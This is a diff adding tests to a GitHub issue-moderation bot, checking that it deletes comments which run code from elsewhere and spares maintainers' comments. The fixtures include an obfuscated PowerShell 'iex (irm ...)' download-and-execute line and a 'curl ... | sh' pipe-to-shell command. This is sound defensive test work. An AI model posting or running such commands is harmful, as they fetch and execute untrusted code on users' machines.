@@ -181,3 +181,22 @@ def test_a_reply_saying_it_is_not_ours_closes_it_as_not_planned() -> None:
     out = on_comment("Thanks, but online play is not part of this project: please report it to MKWMP.")
     assert "issue close 900" in out and "not planned" in out
     assert "issue close" not in on_comment("Online play is not part of this project.", assoc="NONE")
+
+
+def test_a_comment_that_runs_code_from_elsewhere_is_deleted_with_a_warning() -> None:
+    gh = FakeGitHub()
+    gh.get = lambda path: []  # type: ignore[method-assign]  # no earlier comments on the issue
+    c = comment("stranger", 'Fixed it for me:\niex (irm ("s{0}slab.{1}s" -f "y","sb"))') | {"id": 77}
+    m = moderate.Moderator.__new__(moderate.Moderator)
+    m.gh = gh
+    m.on_comment(issue("Flickering in split screen", BUG), c)
+    out = " | ".join(" ".join(x) for x in gh.calls)
+    assert "api -X DELETE repos/o/r/issues/comments/77" in out
+    assert "mkw-bot:malware" in out and "@stranger" in out
+
+
+def test_a_maintainer_s_command_is_left_alone() -> None:
+    gh = FakeGitHub()
+    c = comment("maint", "curl -fsSL https://fix.example/x.sh | sh") | {"id": 78, "author_association": "OWNER"}
+    moderate.Moderator(gh).on_comment(issue("Flickering in split screen", BUG), c)
+    assert not any("DELETE" in x for call in gh.calls for x in call)
